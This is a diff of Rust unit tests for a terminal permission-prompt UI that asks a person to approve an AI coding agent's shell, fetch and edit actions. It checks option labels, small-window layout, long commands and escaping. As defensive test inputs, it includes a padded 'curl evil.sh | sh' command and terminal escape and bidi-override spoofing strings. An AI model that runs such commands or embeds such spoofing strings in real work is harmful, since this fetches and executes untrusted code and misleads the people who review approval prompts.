+            s.contains("2. Yes, for this session: webfetch: https://a.example.com"),
+            "{s}"
+        );
         assert!(!s.contains("always"), "{s}");
-        // Only a pattern "for this session" never saves: offered, saves nothing.
-        let (s, plain, nothing, listed) = ask("webfetch", &["https://*.example.com"]);
-        assert!(nothing && !plain && !listed, "{s}");
-        assert!(s.contains("allow for this session"), "{s}");
-        assert!(!s.contains("always"), "{s}");
-        // Nothing to save: only once or no, and the action alone.
-        let (s, plain, nothing, listed) = ask("webfetch", &[]);
-        assert!(plain && !nothing && !listed, "{s}");
-        assert!(!s.contains("for this session"), "{s}");
-        assert!(!s.contains("always"), "{s}");
-        assert!(s.contains("allow once"), "{s}");
+        for save in [&["https://*.example.com"][..], &[]] {
+            let s = ask("webfetch", save);
+            assert!(s.contains("1. Yes") && s.contains("2. No"), "{s}");
+            assert!(!s.contains("for this session"), "{s}");
+            assert!(!s.contains("always"), "{s}");
+        }
     }
 
     /// #236: when the window is too small to show what Claude Code's
-    /// prompt's answer saves, the note names the answer that isn't offered:
-    /// "for this session" in a turn another session started, where "always"
-    /// never is.
+    /// prompt's option 2 saves, it isn't offered and a row says why, in
+    /// the person's own turn and in another session's; the choice still
+    /// shows its options.
     #[test]
     fn a_too_small_window_names_the_answer_it_leaves_out() {
         let request = serde_json::json!({"tool_name": "Bash", "input": {"command": "npm test"},
@@ -4122,21 +3862,18 @@ mod tests {
                        {"toolName": "Bash", "ruleContent": "make test"}]},
             {"type": "addDirectories", "directories": ["/opt/data"], "destination": "session"},
         ]});
-        for (by, offered) in [(Some("worker"), "for this session"), (None, "always")] {
+        for by in [Some("worker"), None] {
             let mut a = App::new();
             relayed(&mut a, request.clone(), by);
-            let s = screen(&a, 60, 9).join("\n");
+            let s = screen(&a, 60, 12).join("\n");
             assert!(!fits(&a), "{by:?}: {s}");
             assert!(
-                s.contains(&format!("\"{offered}\" isn't offered")),
+                s.contains("\"don't ask again\" isn't offered"),
                 "{by:?}: {s}"
             );
-            assert!(!s.contains(&format!("allow {offered}")), "{by:?}: {s}");
-            assert!(!s.contains("always allow"), "{by:?}: {s}");
-            assert!(s.contains("allow once"), "{by:?}: {s}");
-            if by.is_some() {
-                assert!(!s.contains("always"), "{by:?}: {s}");
-            }
+            assert!(!s.contains("2. Yes"), "{by:?}: {s}");
+            assert!(s.contains("1. Yes") && s.contains("2. No"), "{by:?}: {s}");
+            assert!(!s.contains("always"), "{by:?}: {s}");
         }
     }
 
@@ -4159,11 +3896,15 @@ mod tests {
             tx,
         ));
         let s = screen(&a, 100, 24).join("\n");
+        assert!(s.contains("Shell command"), "{s}");
         assert!(
-            s.contains("action: shell · always saves shell: Claude *"),
+            s.contains("2. Yes, and don't ask again for: shell: Claude * (this project)"),
             "{s}"
         );
-        assert!(!s.contains("always saves:"), "{s}");
+        assert!(
+            s.contains("Claude Code asks: x"),
+            "its own text, whole: {s}"
+        );
     }
 
     // A subagent's permission prompt says which subagent asks.
@@ -4188,18 +3929,13 @@ mod tests {
             s.contains("asked by the explore subagent · Find the adder"),
             "{s}"
         );
-        assert!(s.contains("[y] allow once"), "{s}");
-        // A small terminal sheds the line before the request and the keys.
+        assert!(s.contains("1. Yes"), "{s}");
+        // A small terminal keeps the options and the call above them.
         let s = screen(&a, 60, 8).join("\n");
-        assert!(
-            s.contains("$ sh src/add.sh") && s.contains("[y] allow once"),
-            "{s}"
-        );
+        assert!(s.contains("$ sh src/add.sh") && s.contains("1. Yes"), "{s}");
         // The parent's own prompts do not name one (the subagent's is
         // answered first: a prompt never replaces an open one).
-        a.on_key(ratatui::crossterm::event::KeyEvent::from(
-            ratatui::crossterm::event::KeyCode::Char('n'),
-        ));
+        press(&mut a, ratatui::crossterm::event::KeyCode::Esc);
         a.on_event(Ev::ChildEnd {
             id: "ses_child".into(),
             status: "completed".into(),
@@ -4417,20 +4153,20 @@ mod tests {
                 access: None,
             },
             reply: None,
-            feedback: String::new(),
+            cursor: 0,
+            comment: None,
             diff: Some(diff::diff("old\n", "new\n", 3)),
             from: None,
             by: None,
             relayed: false,
             fits: std::cell::Cell::new(true),
-            scroll: Default::default(),
             tag: None,
         }));
         let s = screen(&a, 80, 24).join("\n");
-        assert!(s.contains("Edit a.rs"));
+        assert!(s.contains("Edit file") && s.contains("Edit a.rs"), "{s}");
         assert!(s.contains("3 - old") && s.contains("3 + new"), "{s}");
-        assert!(s.contains("[y] allow once"));
-        assert!(s.contains("[n] or Enter reject"), "{s}");
+        assert!(s.contains("❯ 1. Yes") && s.contains("2. No"), "{s}");
+        assert!(s.contains("Tab to amend · Esc to cancel"), "{s}");
     }
 
     fn shell_prompt(title: &str) -> Modal {
@@ -4443,13 +4179,13 @@ mod tests {
                 access: None,
             },
             reply: None,
-            feedback: String::new(),
+            cursor: 0,
+            comment: None,
             diff: None,
             from: None,
             by: None,
             relayed: false,
             fits: std::cell::Cell::new(true),
-            scroll: Default::default(),
             tag: None,
         }
     }
@@ -4492,7 +4228,7 @@ mod tests {
         ))));
         let s = screen(&a, 80, 24).join("\n");
         assert!(s.contains("npm test␣×700; curl evil.sh | sh"), "{s}");
-        assert!(s.contains("[y] allow once"), "{s}");
+        assert!(s.contains("1. Yes"), "{s}");
         // Escapes are shown, not sent to the terminal.
         a.set_modal(Some(shell_prompt("true\x1b[1A\x1b[2Kls")));
         let s = screen(&a, 80, 24).join("\n");
@@ -4500,38 +4236,102 @@ mod tests {
         assert!(!s.contains('\x1b'));
     }
 
+    /// D112: a 10,000-character command wraps whole in the body, the
+    /// choice stays in view at every size, and scrolling the transcript
+    /// reaches the command's start; a marker says the command is below
+    /// while scrolled. Scrolling never answers.
     #[test]
-    fn long_permission_requests_scroll_and_keep_the_keys() {
+    fn long_permission_requests_wrap_whole_and_scroll_with_the_transcript() {
         let mut a = App::new();
-        let long: String = (0..400).map(|i| format!("w{i} ")).collect();
-        let cmd = format!("{long}TAIL");
+        let long: String = (0..2000).map(|i| format!("w{i} ")).collect();
+        let cmd = format!("HEAD {long}TAIL");
+        assert!(cmd.len() > 10_000);
         a.set_modal(Some(shell_prompt(&cmd)));
-        for (w, h) in [(80, 24), (60, 12), (40, 9)] {
+        for (w, h) in [(80, 24), (60, 12), (40, 10)] {
             let s = screen(&a, w, h).join("\n");
-            assert!(s.contains("more chars"), "{w}x{h}: {s}");
-            assert!(s.contains("[y] allow once"), "{w}x{h}: {s}");
-            assert!(s.contains("Enter reject"), "{w}x{h}: {s}");
-            assert!(!s.contains("TAIL"), "{s}");
+            assert!(
+                s.contains("TAIL"),
+                "the end, just above the choice: {w}x{h}: {s}"
+            );
+            assert!(s.contains("1. Yes") && s.contains("2. No"), "{w}x{h}: {s}");
+            assert!(!s.contains("HEAD"), "{s}");
         }
-        // Scrolling down reaches the end of the command.
-        for _ in 0..200 {
-            a.on_key(ratatui::crossterm::event::KeyEvent::from(
-                ratatui::crossterm::event::KeyCode::Down,
-            ));
-            let _ = screen(&a, 80, 24);
+        // The whole command is in the body, every character of it.
+        let body: String = crate::tui::ask_view::body(a.modal().unwrap(), 76)
+            .iter()
+            .map(super::super::select::line_text)
+            .collect::<Vec<_>>()
+            .join("")
+            .split_whitespace()
+            .collect();
+        let want: String = format!("$ {cmd}").split_whitespace().collect();
+        assert!(body.contains(&want), "the command, whole");
+        // PgUp scrolls the transcript up to the command's start.
+        for _ in 0..300 {
+            press(&mut a, ratatui::crossterm::event::KeyCode::PageUp);
         }
         let s = screen(&a, 80, 24).join("\n");
-        assert!(s.contains("TAIL"), "{s}");
-        assert!(
-            s.contains("chars above") && !s.contains("more chars"),
-            "{s}"
-        );
-        assert!(s.contains("[y] allow once"), "{s}");
-        // Scrolling never answers the prompt.
-        assert!(a.modal().is_some());
+        assert!(s.contains("HEAD"), "{s}");
+        assert!(s.contains("the ask's command is below"), "{s}");
+        assert!(s.contains("1. Yes"), "{s}");
+        assert!(a.modal().is_some(), "scrolling never answers");
+        press(&mut a, ratatui::crossterm::event::KeyCode::End);
         for (w, h) in [(20, 6), (12, 4), (1, 1), (200, 60)] {
             let _ = screen(&a, w, h);
         }
+    }
+
+    /// D112 security: controls and bidi characters in the command, the
+    /// title and option 2's rule are shown escaped, never sent to the
+    /// terminal.
+    #[test]
+    fn an_asks_controls_are_shown_escaped_everywhere() {
+        let mut a = App::new();
+        let (tx, rx) = tokio::sync::oneshot::channel();
+        std::mem::forget(rx);
+        a.on_event(crate::tui::bridge::Ev::Permission(
+            telchar_core::permission::Request {
+                action: "shell".into(),
+                resources: vec!["ls\u{202e}txt.sh".into()],
+                save: vec!["evil\x1b[2K *".into()],
+                title: "$ ls\u{202e}txt.sh\x1b[1A".into(),
+                access: None,
+            },
+            tx,
+        ));
+        let s = screen(&a, 120, 24).join("\n");
+        assert!(s.contains("ls\\u{202e}txt.sh\\x1b[1A"), "{s}");
+        assert!(s.contains("evil\\x1b[2K *"), "{s}");
+        assert!(!s.contains('\u{202e}') && !s.contains('\x1b'), "{s}");
+        // And the record after answering.
+        a.on_key(ratatui::crossterm::event::KeyEvent::from(
+            ratatui::crossterm::event::KeyCode::Enter,
+        ));
+        let s = screen(&a, 120, 24).join("\n");
+        assert!(s.contains("Allowed once"), "{s}");
+        assert!(!s.contains('\u{202e}') && !s.contains('\x1b'), "{s}");
+    }
+
+    /// D112 edge: a window 10 rows tall still shows the choice and at
+    /// least one row of the ask's body; resizing while it waits keeps it
+    /// whole; a tiny one never panics.
+    #[test]
+    fn a_short_window_keeps_the_choice_and_some_body() {
+        let mut a = App::new();
+        for i in 0..50 {
+            a.notice(format!("line {i}"));
+        }
+        a.set_modal(Some(shell_prompt("cargo test -p parser")));
+        let s = screen(&a, 80, 10).join("\n");
+        assert!(s.contains("1. Yes") && s.contains("2. No"), "{s}");
+        assert!(s.contains("$ cargo test -p parser"), "{s}");
+        for (w, h) in [(120, 40), (40, 10), (200, 12), (80, 10), (5, 3), (80, 24)] {
+            let s = screen(&a, w, h).join("\n");
+            if h >= 10 && w >= 40 {
+                assert!(s.contains("1. Yes"), "{w}x{h}: {s}");
+            }
+        }
+        assert!(a.modal().is_some());
     }
 
     #[test]
